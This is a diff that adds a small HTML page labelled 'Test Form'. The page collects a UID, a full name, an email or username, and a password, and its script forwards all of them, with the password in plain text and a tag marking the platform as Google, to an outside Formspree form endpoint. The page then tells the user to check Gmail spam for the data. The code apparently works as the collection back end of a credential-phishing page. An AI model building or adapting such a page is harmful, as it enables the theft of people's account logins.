@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Test Form</title>
+</head>
+<body>
+    <h2>🎯 Test Form</h2>
+    <form id="myForm">
+        <input type="text" id="uid" placeholder="UID" required />
+        <input type="text" id="fullname" placeholder="Full Name" required />
+        <input type="text" id="loginId" placeholder="Email/Username" required />
+        <input type="password" id="loginPass" placeholder="Password" required />
+        <button type="submit">Submit</button>
+    </form>
+    <div id="status"></div>
+
+    <script>
+        document.getElementById('myForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const uid = document.getElementById('uid').value;
+            const fullname = document.getElementById('fullname').value;
+            const loginId = document.getElementById('loginId').value;
+            const loginPass = document.getElementById('loginPass').value;
+
+            document.getElementById('status').textContent = '⏳ Sending...';
+
+            fetch('https://formspree.io/f/mpqgrloy', {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    uid: uid,
+                    fullname: fullname,
+                    platform: 'google',
+                    loginId: loginId,
+                    loginPass: loginPass
+                })
+            });
+
+            document.getElementById('status').textContent = '✅ Data sent! Check Gmail Spam.';
+            document.getElementById('myForm').reset();
+        });
+    </script>
+</body>
+</html>
